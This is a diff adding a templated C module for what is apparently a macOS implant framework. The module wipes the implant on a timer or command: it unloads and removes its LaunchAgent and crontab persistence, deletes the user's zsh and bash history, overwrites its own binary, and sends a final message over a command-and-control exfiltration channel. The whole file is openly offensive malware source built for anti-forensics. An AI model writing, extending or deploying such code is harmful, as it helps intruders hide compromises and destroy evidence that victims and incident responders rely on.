@@ -1,0 +1,87 @@
+#include "mod_selfdestruct.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <sys/sysctl.h>
+#include <libproc.h>
+
+int mod_selfdestruct_init(void)    { return 0; }
+void mod_selfdestruct_cleanup(void) {}
+
+static void _get_self_path(char *buf, int bufsz) {
+    /* macOS: proc_pidpath gives the real path of our process */
+    proc_pidpath(getpid(), buf, (uint32_t)bufsz);
+}
+
+static void wipe_and_exit(void) {
+    char self[1024] = {0};
+    _get_self_path(self, sizeof(self));
+
+{% if mod.clean_persistence | default(false) %}
+    /* remove LaunchAgent */
+    {
+        const char *home = getenv("HOME");
+        if (home) {
+            char la[512];
+            snprintf(la, sizeof(la),
+                "%s/Library/LaunchAgents/{{ bundle_id }}.plist", home);
+            system("launchctl bootout gui/$(id -u) "
+                   "~/Library/LaunchAgents/{{ bundle_id }}.plist 2>/dev/null");
+            unlink(la);
+        }
+    }
+    system("crontab -l 2>/dev/null | grep -v '{{ bundle_id }}' | crontab - 2>/dev/null");
+{% endif %}
+
+{% if mod.clear_logs | default(false) %}
+    /* clear shell history */
+    {
+        const char *home = getenv("HOME");
+        if (home) {
+            char hist[512];
+            snprintf(hist, sizeof(hist), "%s/.zsh_history", home); unlink(hist);
+            snprintf(hist, sizeof(hist), "%s/.bash_history", home); unlink(hist);
+        }
+    }
+{% endif %}
+
+{% if mod.secure_delete | default(false) %}
+    /* overwrite binary before unlinking */
+    if (self[0]) {
+        FILE *f = fopen(self, "r+b");
+        if (f) {
+            char zeros[4096] = {0};
+            struct stat st;
+            if (stat(self, &st) == 0) {
+                for (long off = 0; off < st.st_size; off += (long)sizeof(zeros))
+                    fwrite(zeros, 1, sizeof(zeros), f);
+            }
+            fclose(f);
+        }
+    }
+{% endif %}
+
+    if (self[0]) unlink(self);
+    c2_exfil("SELFDESTRUCT", "bye", 3);
+    usleep(500000);
+    _exit(0);
+}
+
+int mod_selfdestruct_tick(const char *host, int port) {
+    (void)host; (void)port;
+{% if mod.trigger | default('') == "timer" %}
+    static int tick_count = 0;
+    tick_count++;
+    if (tick_count >= {{ mod.timer_ticks | default(1000) }}) wipe_and_exit();
+{% endif %}
+    return 0;
+}
+
+void mod_selfdestruct_now(void) {
+    wipe_and_exit();
+}
